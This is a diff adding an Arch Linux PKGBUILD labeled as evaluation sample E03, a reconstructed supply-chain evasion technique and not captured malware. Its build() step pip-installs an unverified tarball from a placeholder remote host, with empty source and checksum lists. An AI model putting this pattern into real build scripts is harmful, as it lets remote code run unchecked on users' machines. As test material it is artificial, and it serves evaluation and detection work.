@@ -1,0 +1,13 @@
+# Reconstruction for the evaluation, not captured malware. Technique: a payload in a Python package fetched by pip
+pkgname=sample-evasion-dependency-installer
+pkgver=1.0
+pkgrel=1
+pkgdesc='evaluation sample E03'
+arch=('x86_64')
+license=('custom')
+source=()
+sha256sums=()
+makedepends=('python-pip')
+build() {
+  pip install --target "$srcdir/d" https://example.invalid/pkg.tar.gz
+}
